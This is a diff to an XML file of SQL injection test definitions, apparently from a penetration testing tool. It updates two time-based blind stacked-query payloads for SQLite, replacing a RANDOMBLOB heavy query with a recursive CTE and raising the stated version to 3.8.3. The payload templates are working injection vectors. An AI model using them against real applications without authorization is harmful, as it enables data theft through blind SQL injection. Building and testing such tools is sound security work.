@@ -566,15 +566,15 @@
     </test>
 
     <test>
-        <title>SQLite &gt; 2.0 stacked queries (heavy query - comment)</title>
+        <title>SQLite &gt;= 3.8.3 stacked queries (heavy query - comment)</title>
         <stype>4</stype>
         <level>3</level>
         <risk>2</risk>
         <clause>1-8</clause>
         <where>1</where>
-        <vector>;SELECT (CASE WHEN ([INFERENCE]) THEN (LIKE('ABCDEFG',UPPER(HEX(RANDOMBLOB([SLEEPTIME]00000000/2))))) ELSE [RANDNUM] END)</vector>
+        <vector>;SELECT (CASE WHEN ([INFERENCE]) THEN (WITH r(i) AS (SELECT 1 UNION ALL SELECT 1 FROM r LIMIT [SLEEPTIME]000000*5) SELECT COUNT(*) FROM r) ELSE [RANDNUM] END)</vector>
         <request>
-            <payload>;SELECT LIKE('ABCDEFG',UPPER(HEX(RANDOMBLOB([SLEEPTIME]00000000/2))))</payload>
+            <payload>;SELECT (WITH r(i) AS (SELECT 1 UNION ALL SELECT 1 FROM r LIMIT [SLEEPTIME]000000*5) SELECT COUNT(*) FROM r)</payload>
             <comment>--</comment>
         </request>
         <response>
@@ -582,27 +582,27 @@
         </response>
         <details>
             <dbms>SQLite</dbms>
-            <dbms_version>&gt; 2.0</dbms_version>
+            <dbms_version>&gt;= 3.8.3</dbms_version>
         </details>
     </test>
 
     <test>
-        <title>SQLite &gt; 2.0 stacked queries (heavy query)</title>
+        <title>SQLite &gt;= 3.8.3 stacked queries (heavy query)</title>
         <stype>4</stype>
         <level>5</level>
         <risk>2</risk>
         <clause>1-8</clause>
         <where>1</where>
-        <vector>;SELECT (CASE WHEN ([INFERENCE]) THEN (LIKE('ABCDEFG',UPPER(HEX(RANDOMBLOB([SLEEPTIME]00000000/2))))) ELSE [RANDNUM] END)</vector>
+        <vector>;SELECT (CASE WHEN ([INFERENCE]) THEN (WITH r(i) AS (SELECT 1 UNION ALL SELECT 1 FROM r LIMIT [SLEEPTIME]000000*5) SELECT COUNT(*) FROM r) ELSE [RANDNUM] END)</vector>
         <request>
-            <payload>;SELECT LIKE('ABCDEFG',UPPER(HEX(RANDOMBLOB([SLEEPTIME]00000000/2))))</payload>
+            <payload>;SELECT (WITH r(i) AS (SELECT 1 UNION ALL SELECT 1 FROM r LIMIT [SLEEPTIME]000000*5) SELECT COUNT(*) FROM r)</payload>
         </request>
         <response>
             <time>[DELAYED]</time>
         </response>
         <details>
             <dbms>SQLite</dbms>
-            <dbms_version>&gt; 2.0</dbms_version>
+            <dbms_version>&gt;= 3.8.3</dbms_version>
         </details>
     </test>
 
